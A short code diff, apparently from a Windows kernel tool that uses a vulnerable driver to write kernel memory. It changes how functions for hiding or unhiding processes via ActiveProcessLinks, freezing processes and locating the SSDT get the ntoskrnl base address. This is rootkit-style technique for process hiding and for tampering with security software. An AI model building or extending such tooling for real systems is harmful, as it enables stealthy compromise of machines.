@@ -122,14 +122,7 @@ void unhidebyaddr(VulnerableDriver& driver, UINT64 addr, const kerneloffsets& of
     driver.Write(systemeprocess + offsets.EP_ActiveProcessLinks, addr + offsets.EP_ActiveProcessLinks);
 }
 
-UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
 
-    LPVOID drivers[1024];
-    DWORD filler;
-    if (EnumDeviceDrivers(drivers, sizeof(drivers), &filler)){
-        return (UINT64)drivers[0];
-    }
-}
 
 UINT64 getkrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets, const char* targetName) {
     DWORD myPid = GetCurrentProcessId();
@@ -203,7 +196,7 @@ void freezer(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffs
 }
 
 void ssdt(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffsets& offsets) {
-    UINT64 ntobase = getntoskrnlbase(driver, offsets);
+    UINT64 ntobase = offsets.NTOSKRNLbase;
     UINT64 kesdt = ntobase + offsets.KeServiceDescriptorTable;
     UINT64 kesdtbase = 0;
 
